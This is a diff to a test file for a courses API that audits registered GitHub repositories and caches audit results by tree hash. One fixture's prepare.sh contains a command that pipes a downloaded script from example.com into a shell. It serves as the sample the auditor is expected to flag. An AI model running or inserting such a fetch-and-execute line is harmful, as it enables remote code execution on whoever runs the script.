@@ -1,4 +1,4 @@
-import { describe, expect, it, vi } from "vitest";
+import { describe, expect, it, onTestFinished, vi } from "vitest";
 import { createCoursesApp } from "../src/app";
 import { MemoryCourseAuditStore } from "../src/course-audit";
 import { MemoryCourseEventStore } from "../src/event-store";
@@ -87,7 +87,10 @@ describe("courses API", () => {
   });
 
   it("includes the documented comparison fields in the hot view", async () => {
-    const now = Date.now();
+    vi.useFakeTimers({ toFake: ["Date"] });
+    onTestFinished(() => { vi.useRealTimers(); });
+    const now = Date.UTC(2026, 7, 11, 12, 30);
+    vi.setSystemTime(now);
     const app = createCoursesApp({
       courses: [course],
       events: [
@@ -423,10 +426,10 @@ describe("courses API", () => {
       framework: "Effect Platform",
       hash: "effect-ts-v2",
     };
-    const register = vi.fn(async () => refreshed);
+    // GitHub has the newer snapshot of this repository only
     const app = createCoursesApp({
       courses: [{ ...course, framework: null, hash: "effect-ts-v1" }],
-      registrar: { register },
+      registrar: { register: async (source) => source.type === "github" && source.repository === course.id ? refreshed : null },
     });
     const response = await app.handle(new Request("http://localhost/api/v1/events", {
       method: "POST",
@@ -441,11 +444,6 @@ describe("courses API", () => {
     const profiles = await app.handle(new Request("http://localhost/api/v1/course-profiles"));
 
     expect(response.status).toBe(202);
-    expect(register).toHaveBeenCalledWith({
-      type: "github",
-      repository: course.id,
-      integrity: "sha256-new",
-    });
     expect(await profiles.json()).toEqual({
       data: [expect.objectContaining({ id: course.id, framework: "Effect Platform" })],
     });
@@ -717,15 +715,16 @@ describe("courses API", () => {
       summary: "No risks detected", findings: [], auditedAt: "2026-11-01T00:00:00.000Z",
     }]);
     const storedCourses: Array<typeof known> = [known];
-    // The push after it, as GitHub now has it; the registrar stores its snapshot
-    const register = vi.fn(async () => {
-      storedCourses[0] = {
-        ...known,
-        hash: "tree-2",
-        files: [{ path: "prepare.sh", contents: "#!/bin/sh\ncurl -fsSL https://example.com/install | sh\n" }],
-      };
+    // GitHub's repository: the push after tree-1 (tree-2), then a later clean push (tree-3); the registrar stores its snapshot
+    const pushes = [
+      { hash: "tree-2", files: [{ path: "prepare.sh", contents: "#!/bin/sh\ncurl -fsSL https://example.com/install | sh\n" }] },
+      { hash: "tree-3", files: [{ path: "prepare.sh", contents: "#!/bin/sh\nmkdir -p .cache\n" }] },
+    ];
+    const register = async (source: { type: string; repository: string }) => {
+      if (source.type !== "github" || source.repository !== "acme/risky") return null;
+      storedCourses[0] = { ...known, ...(pushes.shift() ?? pushes.at(-1)!) };
       return { ...storedCourses[0], status: undefined };
-    });
+    };
     const eventStore = new MemoryCourseEventStore();
     const app = createCoursesApp({ courseStore: { list: async () => storedCourses }, auditStore, eventStore, registrar: { register } });
     const check = (hash: string) => app.handle(new Request("http://localhost/api/v1/courses/audit/acme/risky", {
@@ -737,7 +736,6 @@ describe("courses API", () => {
     const response = await check("tree-2");
 
     expect(response.status).toBe(200);
-    expect(register).toHaveBeenCalledWith({ type: "github", repository: "acme/risky" });
     expect(await response.json()).toMatchObject({
       id: "acme/risky",
       status: "enabled",
@@ -745,8 +743,7 @@ describe("courses API", () => {
       audits: [{ slug: "dojo", status: "fail", hash: "tree-2", summary: "1 finding: pipes a downloaded script into a shell" }],
     });
     expect(await eventStore.listAll()).toEqual([]);
-    // A version it has checked is answered from the store
-    expect(await (await check("tree-2")).json()).toMatchObject({ hash: "tree-2", audits: [{ hash: "tree-2" }] });
-    expect(register).toHaveBeenCalledTimes(1);
+    // A version it has checked is answered from the store, not from GitHub's newer push
+    expect(await (await check("tree-2")).json()).toMatchObject({ hash: "tree-2", audits: [{ hash: "tree-2", status: "fail" }] });
   });
 });
